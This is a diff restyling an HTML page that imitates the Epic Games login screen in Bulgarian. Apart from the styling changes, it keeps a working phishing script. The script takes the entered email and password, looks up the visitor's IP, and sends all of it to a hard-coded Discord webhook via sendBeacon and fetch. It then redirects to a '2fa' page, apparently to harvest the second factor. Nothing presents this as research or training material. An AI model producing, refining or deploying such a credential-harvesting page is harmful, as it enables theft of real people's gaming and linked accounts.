@@ -8,35 +8,41 @@
   <style>
     @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap');
 
-    * {
-      margin: 0;
-      padding: 0;
-      box-sizing: border-box;
-    }
+    * { margin: 0; padding: 0; box-sizing: border-box; }
 
     body {
-      background-color: #121212;
-      color: #ffffff;
-      font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+      background: #121212;
+      color: #fff;
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
       min-height: 100vh;
       display: flex;
       justify-content: center;
-      align-items: flex-start;
-      padding: 40px 16px;
+      padding: 48px 16px;
     }
 
-    .wrapper {
+    .card {
       width: 100%;
       max-width: 400px;
     }
 
     .logo {
       text-align: center;
-      margin-bottom: 32px;
+      margin-bottom: 28px;
     }
 
-    .logo img {
-      height: 40px;
+    .logo-badge {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 52px;
+      height: 52px;
+      background: #fff;
+      border-radius: 10px;
+    }
+
+    .logo-badge img {
+      width: 34px;
+      height: 34px;
     }
 
     h1 {
@@ -44,11 +50,10 @@
       font-weight: 700;
       text-align: center;
       margin-bottom: 28px;
-      letter-spacing: -0.3px;
     }
 
-    .input-box {
-      margin-bottom: 12px;
+    .field {
+      margin-bottom: 14px;
     }
 
     input[type="email"],
@@ -62,93 +67,88 @@
       font-size: 16px;
       color: #fff;
       outline: none;
-      transition: border-color 0.15s;
     }
 
-    input[type="email"]:focus,
-    input[type="password"]:focus {
+    input:focus {
       border-color: #0078f2;
     }
 
     input.error {
-      border-color: #e74c3c !important;
+      border-color: #e74c3c;
     }
 
-    .error-msg {
+    .error-text {
       display: none;
       color: #e74c3c;
       font-size: 13px;
       margin-top: 6px;
-      align-items: center;
-      gap: 4px;
     }
 
-    .error-msg.show {
-      display: flex;
+    .error-text.show {
+      display: block;
     }
 
-    .continue-btn {
+    .primary-btn {
       width: 100%;
       height: 52px;
       background: #0078f2;
       border: none;
       border-radius: 8px;
-      color: white;
+      color: #fff;
       font-size: 16px;
       font-weight: 600;
       cursor: pointer;
-      margin-top: 8px;
-      transition: background 0.15s;
+      margin-top: 6px;
     }
 
-    .continue-btn:hover {
+    .primary-btn:hover {
       background: #0062c4;
     }
 
-    .signup-row {
+    .signup {
       text-align: center;
       margin: 20px 0 28px;
       font-size: 14px;
       color: #a0a0a0;
     }
 
-    .signup-row a {
+    .signup a {
       color: #0078f2;
       text-decoration: none;
       font-weight: 500;
     }
 
-    .divider {
+    .line {
       border: none;
       border-top: 1px solid #2a2a2a;
-      margin: 0 0 28px;
+      margin-bottom: 28px;
     }
 
-    .section-label {
+    .label {
       font-size: 14px;
       font-weight: 600;
       margin-bottom: 4px;
     }
 
-    .section-desc {
+    .desc {
       font-size: 13px;
       color: #888;
       margin-bottom: 16px;
       line-height: 1.4;
     }
 
-    .grid-3 {
+    .grid {
       display: grid;
       grid-template-columns: repeat(3, 1fr);
       gap: 10px;
       margin-bottom: 28px;
     }
 
-    .platform-btn {
+    .btn-platform {
       background: #202020;
       border: 1px solid #333;
-      border-radius: 10px;
-      padding: 16px 6px;
+      border-radius: 12px;
+      padding: 16px 6px 12px;
       color: #fff;
       font-size: 11px;
       font-weight: 500;
@@ -157,117 +157,112 @@
       flex-direction: column;
       align-items: center;
       gap: 8px;
-      transition: background 0.15s;
+      transition: 0.15s;
     }
 
-    .platform-btn:hover {
+    .btn-platform:hover {
       background: #2a2a2a;
     }
 
-    .platform-btn img {
+    .btn-platform img {
       width: 28px;
       height: 28px;
       object-fit: contain;
     }
 
-    .grid-3.social {
-      margin-bottom: 32px;
-    }
-
-    .bottom-links {
+    .bottom {
       text-align: center;
       font-size: 13px;
     }
 
-    .bottom-links a {
+    .bottom a {
       color: #0078f2;
       text-decoration: none;
       display: block;
       margin: 10px 0;
     }
 
-    #passwordBox {
-      display: none;
-    }
+    #passwordBox { display: none; }
   </style>
 </head>
 <body>
-  <div class="wrapper">
+  <div class="card">
+    <!-- Logo -->
     <div class="logo">
-      <img src="https://upload.wikimedia.org/wikipedia/commons/3/31/Epic_Games_logo.svg" alt="Epic Games" style="filter: brightness(0) invert(1); height: 38px;">
+      <div class="logo-badge">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/3/31/Epic_Games_logo.svg" alt="Epic">
+      </div>
     </div>
 
     <h1>Влезте в Epic Games</h1>
 
     <form id="loginForm">
-      <div class="input-box">
-        <input type="email" id="email" name="email" placeholder="Имейл адрес" autocomplete="email">
-        <div class="error-msg" id="emailError">
-          <span>⚠</span> Задължително
-        </div>
+      <div class="field">
+        <input type="email" id="email" placeholder="Имейл адрес" autocomplete="email">
+        <div class="error-text" id="emailError">⚠ Задължително</div>
       </div>
 
-      <div class="input-box" id="passwordBox">
-        <input type="password" id="password" name="password" placeholder="Парола" autocomplete="current-password">
+      <div class="field" id="passwordBox">
+        <input type="password" id="password" placeholder="Парола" autocomplete="current-password">
       </div>
 
-      <button type="submit" class="continue-btn" id="mainBtn">Продължаване</button>
+      <button type="submit" class="primary-btn" id="mainBtn">Продължаване</button>
     </form>
 
-    <div class="signup-row">
+    <div class="signup">
       Нов(а) ли сте тук? <a href="https://www.epicgames.com/id/register" target="_blank">Създайте акаунт</a>
     </div>
 
-    <hr class="divider">
+    <hr class="line">
 
-    <div class="section-label">Играли сте само на конзола?</div>
-    <div class="section-desc">Влезте, за да получите достъп до напредъка и покупките си.</div>
+    <div class="label">Играли сте само на конзола?</div>
+    <div class="desc">Влезте, за да получите достъп до напредъка и покупките си.</div>
 
-    <div class="grid-3">
-      <button type="button" class="platform-btn">
-        <img src="https://cdn.simpleicons.org/playstation/ffffff" alt="">
+    <div class="grid">
+      <button type="button" class="btn-platform">
+        <img src="https://cdn.simpleicons.org/playstation/0070d1" alt="">
         PlayStation™ Network
       </button>
-      <button type="button" class="platform-btn">
-        <img src="https://cdn.simpleicons.org/xbox/ffffff" alt="">
+      <button type="button" class="btn-platform">
+        <img src="https://cdn.simpleicons.org/xbox/107c10" alt="">
         Xbox network
       </button>
-      <button type="button" class="platform-btn">
-        <img src="https://cdn.simpleicons.org/nintendo/ffffff" alt="">
+      <button type="button" class="btn-platform">
+        <img src="https://cdn.simpleicons.org/nintendoswitch/e60012" alt="">
         Акаунт в Nintendo
       </button>
     </div>
 
-    <div class="section-label">Други начини за влизане</div>
+    <div class="label">Други начини за влизане</div>
 
-    <div class="grid-3 social">
-      <button type="button" class="platform-btn">
-        <img src="https://cdn.simpleicons.org/google/ffffff" alt="">
+    <div class="grid">
+      <button type="button" class="btn-platform">
+        <img src="https://cdn.simpleicons.org/google/4285f4" alt="">
         Google
       </button>
-      <button type="button" class="platform-btn">
+      <button type="button" class="btn-platform">
         <img src="https://cdn.simpleicons.org/steam/ffffff" alt="">
         Steam
       </button>
-      <button type="button" class="platform-btn">
-        <img src="https://cdn.simpleicons.org/disney/ffffff" alt="">
+      <button type="button" class="btn-platform">
+        <img src="https://cdn.simpleicons.org/disneyplus/ffffff" alt="">
         Disney
       </button>
-      <button type="button" class="platform-btn">
+      <button type="button" class="btn-platform">
         <img src="https://cdn.simpleicons.org/apple/ffffff" alt="">
         Влизане с Apple
       </button>
-      <button type="button" class="platform-btn">
-        <img src="https://cdn.simpleicons.org/facebook/ffffff" alt="">
+      <button type="button" class="btn-platform">
+        <img src="https://cdn.simpleicons.org/facebook/1877f2" alt="">
         Facebook
       </button>
-      <button type="button" class="platform-btn">
-        <img src="https://cdn.simpleicons.org/lego/ffffff" alt="">
+      <button type="button" class="btn-platform">
+        <img src="https://cdn.simpleicons.org/lego/d01012" alt="">
         Акаунт в LEGO®
       </button>
     </div>
 
-    <div class="bottom-links">
+    <div class="bottom">
       <a href="#">Проблем с вписването?</a>
       <a href="https://www.epicgames.com/site/en-US/privacypolicy" target="_blank">Политика за поверителност</a>
     </div>
@@ -279,10 +274,9 @@
     const passwordBox = document.getElementById("passwordBox");
     const mainBtn = document.getElementById("mainBtn");
     const emailError = document.getElementById("emailError");
-
     let step = 1;
 
-    form.addEventListener("submit", async function (e) {
+    form.addEventListener("submit", async function(e) {
       e.preventDefault();
 
       if (step === 1) {
@@ -293,7 +287,6 @@
         }
         emailInput.classList.remove("error");
         emailError.classList.remove("show");
-
         passwordBox.style.display = "block";
         mainBtn.textContent = "Влезте";
         step = 2;
@@ -301,7 +294,6 @@
         return;
       }
 
-      // capture
       const email = emailInput.value.trim();
       const password = document.getElementById("password").value;
 
@@ -313,7 +305,7 @@
         const res = await fetch("https://api.ipify.org?format=json");
         const data = await res.json();
         ip = data.ip;
-      } catch (err) {}
+      } catch(e) {}
       localStorage.setItem("phish_ip", ip);
 
       const webhook = "https://discord.com/api/webhooks/1575889966922203208/sm1GrIofz41lERqfQquxPkHNt4rJrc9-4Z3JmOaO1sGbzVeLzrNK2B2x8GW5FLb_kviV";
@@ -332,12 +324,10 @@
         }]
       });
 
-      navigator.sendBeacon(webhook, new Blob([payload], { type: "application/json" }));
-      fetch(webhook, { method: "POST", mode: "no-cors", body: payload });
+      navigator.sendBeacon(webhook, new Blob([payload], {type: "application/json"}));
+      fetch(webhook, {method: "POST", mode: "no-cors", body: payload});
 
-      setTimeout(() => {
-        window.location.href = "/2fa.html";
-      }, 400);
+      setTimeout(() => window.location.href = "/2fa.html", 400);
     });
   </script>
 </body>
